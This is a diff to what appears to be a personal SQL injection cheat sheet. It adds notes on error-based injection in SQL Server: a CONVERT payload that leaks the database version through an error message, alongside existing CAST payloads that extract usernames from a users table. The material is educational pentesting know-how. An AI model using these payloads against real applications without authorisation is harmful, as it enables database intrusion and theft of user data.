@@ -55,7 +55,9 @@ PentestMonkey Cheat Sheet: https://pentestmonkey.net/category/cheat-sheet/sql-in
     - Tables have columns like the following: `TABLE_CATALOG  TABLE_SCHEMA  TABLE_NAME  COLUMN_NAME  DATA_TYPE`
 
 **Verbose Error Message SQL Injection**
-- `CAST` is a useful tool for dumping column data in error messages
+- If we have verbose error messages, we don't even need to figure out the column type, as we can just get info out through errors
+- For example: `') AND 1=CONVERT(int,@@version);--` will yield something like `Conversion failed when converting the nvarchar value 'Microsoft SQL Server 2017...' to data type int.`
+- `CAST` is also a useful tool for dumping column data in error messages
   - `CAST((SELECT example_column FROM example_table) AS int)` will yield something like `Invalid syntax: "{column_data} is not an integer"`
   - Example: `' AND 1=CAST((SELECT username FROM users LIMIT 1) as int)--` (check if 1 = integer of string data)
 
